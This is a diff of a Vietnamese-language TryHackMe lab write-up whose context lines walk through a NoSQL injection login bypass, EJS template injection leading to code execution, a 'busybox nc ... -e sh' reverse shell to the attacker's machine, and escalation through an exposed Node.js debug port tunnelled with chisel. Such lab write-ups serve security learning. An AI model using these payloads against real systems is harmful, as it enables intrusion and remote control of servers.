@@ -51,7 +51,7 @@ Nmap done: 1 IP address (1 host up) scanned in 14.33 seconds
 
 Mình truy cập vào dịch vụ `http` thì trang web render ra 1 form đăng nhập, không có bất kì thông tin đăng nhập nào bị lộ khi kiểm tra mã nguồn, và cũng không có tệp ẩn nào được tìm thấy.
 
-![alt text](./assets/image-1.png)
+![alt text](assets/image-1.png)
 
 Sử dụng `gobuster` để tìm kiếm các endpoint thì chỉ phát hiện 2 endpoint và `/staff` thì yêu cầu xác thực
 
@@ -86,11 +86,11 @@ Giải thích nhanh về payload:
 
 Nếu ứng dụng không kiểm tra kiểu dữ liệu đầu vào mà truyền trực tiếp object từ `req.body` vào truy vấn `findOne()`, MongoDB sẽ hiểu `$ne` là toán tử truy vấn (`username != "1"` và `password != "1"`). Điều kiện này đúng với hầu hết user nên truy vấn sẽ trả về bản ghi đầu tiên khớp điều kiện, cho phép đăng nhập mà không cần biết mật khẩu.
 
-![alt text](./assets/image-2.png)
+![alt text](assets/image-2.png)
 
 Tài khoản đăng nhập đã hợp lệ, tuy nhiên đây không phải là tài khoản nhân viên nên chúng ta không có quyền truy cập vào `/staff`.
 
-![alt text](./assets/image-3.png)
+![alt text](assets/image-3.png)
 
 Mình nhận thấy ở ô `username` của form đăng nhập có hiển thị sẵn tên tài khoản là `attendant` nên mình thử đăng nhập vào tài khoản này bằng cách chỉnh sửa payload thành:
 
@@ -102,7 +102,7 @@ Bây giờ thì đã đăng nhập thành công và mình được chuyển hư�
 
 ### 4.2. Khai thác lỗ hổng SSTI trên EJS template engine
 
-![alt text](./assets/image-4.png)
+![alt text](assets/image-4.png)
 
 Ứng dụng tên là Cabana Desk cho phép chúng ta chỉnh sửa mẫu và ấn `preview` để render template  ra màn hình. Như ta có thể thấy biến `guest` đang mang giá trị là attendant.
 
@@ -110,7 +110,7 @@ Bây giờ thì đã đăng nhập thành công và mình được chuyển hư�
 
 Vì vậy mình sẽ test thử `SSTI` bằng cách thay `guest` bằng `7*7`, kết quả hiển thị là `49`, ta có thể xác nhận rằng ứng dụng này có tồn tại lỗ hổng `SSTI`. 
 
-![alt text](./assets/image-5.png)
+![alt text](assets/image-5.png)
 
 
 Việc tiếp theo là khai thác lỗ hổng này để thực thi RCE, các bạn có thể tham khảo payload tại [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings/blob/master/Server%20Side%20Template%20Injection/JavaScript.md)
@@ -144,13 +144,13 @@ Output hiển thị kết quả trả về của lệnh `id`, thực hiện RCE 
 global.process.mainModule.require("child_process").execSync("busybox nc 192.168.165.100 4444 -e sh").toString()
 ```
 
-![alt text](./assets/image-6.png)
+![alt text](assets/image-6.png)
 
 Mình thực hiện lấy reverse shell thành công và người dùng hiện tại đang là `poolside`, xem qua thư mục home thì còn 2 user khác là `pipelinesvc` và `ubuntu` nhưng không có quyền truy cập.
 
 Truy cập vào `/home/poolside` và ta lấy được user flag.
 
-![alt text](./assets/image-7.png)
+![alt text](assets/image-7.png)
 
 ```text 
 THM{w4rm_s3ss10n_h1j4ck3d}
@@ -168,11 +168,11 @@ sudo: a password is required
 
 Tiếp theo mình liệt kê các file có bit SUID bằng lệnh `find / -perm -4000 2>/dev/null` nhưng cũng không phát hiện binary nào bất thường có thể lợi dụng để leo quyền.
 
-![alt text](./assets/image-8.png)
+![alt text](assets/image-8.png)
 
 Sau khi chạy 2 lệnh trên mà không thu được gì hữu ích, mình kiểm tra các tiến trình đang chạy bằng `ps auxww` và để ý thấy có một tiến trình Node.js khác đang chạy dưới quyền `pipelinesvc`:
 
-![alt text](./assets/image-9.png)
+![alt text](assets/image-9.png)
 
 
 ```bash
@@ -182,7 +182,7 @@ poolside     601  1.2  4.4 1043876 88304 ?       Ssl  15:12   0:11 /usr/bin/node
 
 Sau khi tham khảo [bài viết này](https://nodejs.org/learn/getting-started/debugging), mình biết được `--inspect` là cờ bật chế độ gỡ lỗi (Node.js Inspector), cho phép thực thi mã tùy ý nếu truy cập được vào phiên debug.
 
-![alt text](./assets/image-10.png)
+![alt text](assets/image-10.png)
 
 Do cổng debug này chỉ lắng nghe trên giao diện `loopback` (`127.0.0.1`) của máy mục tiêu nên từ máy attacker không thể kết nối trực tiếp được. Để giải quyết vấn đề này, mình sử dụng `chisel` — một công cụ hỗ trợ `tunneling / reverse port forwarding` qua HTTP — để chuyển tiếp port `9229` từ máy mục tiêu về máy attacker.
 
@@ -202,7 +202,7 @@ Z1nQ in ~/TryHackMe
 Serving HTTP on 0.0.0.0 port 8000 (http://0.0.0.0:8000/) ...
 ```
 
-![alt text](./assets/image-11.png)
+![alt text](assets/image-11.png)
 
 Sau khi tải xong thì cấp quyền thực thi cho file này: `chmod +x /tmp/chisel`
 
@@ -214,7 +214,7 @@ Sau khi tải xong thì cấp quyền thực thi cho file này: `chmod +x /tmp/c
 
 Sau khi tạo tunnel thành công, trên trình duyệt của máy attacker, mình truy cập `chrome://inspect` -> **Configure...** -> nhập `127.0.0.1:9229`. Khi thấy **Remote Target** hiển thị tiến trình `processor.js`, mình nhấn **inspect** để mở DevTools rồi chuyển sang tab **Console**.
 
-![alt text](./assets/image-12.png)
+![alt text](assets/image-12.png)
 
 Vì mã JavaScript chạy trong Console này được thực thi trực tiếp trong runtime của tiến trình `processor.js`, mình thử nạp `child_process` để kiểm tra user hiện tại:
 
@@ -224,7 +224,7 @@ process.mainModule.require("child_process").execSync("id").toString()
 
 Kết quả:
 
-![alt text](./assets/image-13.png)
+![alt text](assets/image-13.png)
 
 Để có shell cho dễ làm việc, mình bật `penelope -p 4445` rồi gửi tiếp lệnh cho inspector để nó gọi ngược shell về máy attacker:
 
